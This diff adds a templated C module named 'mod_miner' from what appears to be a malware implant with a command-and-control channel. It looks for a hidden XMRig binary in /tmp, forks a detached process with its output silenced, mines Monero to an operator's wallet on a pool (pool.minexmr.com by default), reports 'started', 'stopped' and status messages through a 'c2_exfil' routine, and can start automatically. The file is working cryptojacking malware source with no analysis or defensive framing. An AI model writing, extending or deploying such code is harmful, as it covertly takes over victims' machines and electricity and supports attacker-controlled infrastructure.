@@ -1,0 +1,101 @@
+#include "mod_miner.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <signal.h>
+#include <pthread.h>
+#include <sys/wait.h>
+#include <time.h>
+
+static pid_t  _miner_pid     = 0;
+static int    _miner_running = 0;
+static pthread_mutex_t _miner_mtx = PTHREAD_MUTEX_INITIALIZER;
+
+int mod_miner_init(void)    { return 0; }
+void mod_miner_cleanup(void) { mod_miner_stop(); }
+
+int mod_miner_running(void) {
+    pthread_mutex_lock(&_miner_mtx);
+    int r = _miner_running;
+    pthread_mutex_unlock(&_miner_mtx);
+    return r;
+}
+
+void mod_miner_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    pthread_mutex_lock(&_miner_mtx);
+    if (_miner_running) { pthread_mutex_unlock(&_miner_mtx); return; }
+
+    /* xmrig dropped to /tmp or in $PATH */
+    const char *pool    = "{{ mod.pool | default('pool.minexmr.com:4444') }}";
+    const char *wallet  = "{{ mod.wallet | default('') }}";
+    const char *threads = "{{ mod.threads | default('2') }}";
+
+    if (!wallet[0]) { pthread_mutex_unlock(&_miner_mtx); return; }
+
+    /* look for xmrig binary */
+    const char *candidates[] = {
+        "/tmp/.xmrig", "/tmp/xmrig",
+        "/usr/local/bin/xmrig", NULL
+    };
+    const char *xmrig = NULL;
+    for (int i = 0; candidates[i]; i++)
+        if (access(candidates[i], X_OK) == 0) { xmrig = candidates[i]; break; }
+
+    if (!xmrig) {
+        /* Download via curl — last resort */
+        c2_exfil("MINER", "xmrig_not_found", 15);
+        pthread_mutex_unlock(&_miner_mtx);
+        return;
+    }
+
+    pid_t pid = fork();
+    if (pid == 0) {
+        /* detach from terminal */
+        setsid();
+        /* redirect stdout/stderr to /dev/null */
+        int nfd = open("/dev/null", O_RDWR);
+        if (nfd >= 0) { dup2(nfd, STDIN_FILENO); dup2(nfd, STDOUT_FILENO); dup2(nfd, STDERR_FILENO); close(nfd); }
+        execl(xmrig, xmrig,
+              "-o", pool, "-u", wallet, "-p", "x",
+              "-t", threads, "--no-cpu-usage-report",
+              NULL);
+        _exit(1);
+    }
+    if (pid > 0) {
+        _miner_pid     = pid;
+        _miner_running = 1;
+        c2_exfil("MINER", "started", 7);
+    }
+    pthread_mutex_unlock(&_miner_mtx);
+}
+
+void mod_miner_stop(void) {
+    pthread_mutex_lock(&_miner_mtx);
+    if (_miner_pid > 0) {
+        kill(_miner_pid, SIGTERM);
+        waitpid(_miner_pid, NULL, WNOHANG);
+        _miner_pid     = 0;
+        _miner_running = 0;
+        c2_exfil("MINER", "stopped", 7);
+    }
+    pthread_mutex_unlock(&_miner_mtx);
+}
+
+void mod_miner_status(const char *host, int port) {
+    (void)host; (void)port;
+    pthread_mutex_lock(&_miner_mtx);
+    const char *msg = _miner_running ? "running" : "stopped";
+    c2_exfil("MINER_STATUS", msg, (int)strlen(msg));
+    pthread_mutex_unlock(&_miner_mtx);
+}
+
+{% if mod.auto_start | default(false) %}
+void mod_miner_auto_start(void) {
+    mod_miner_trigger(NULL, 0);
+}
+{% endif %}
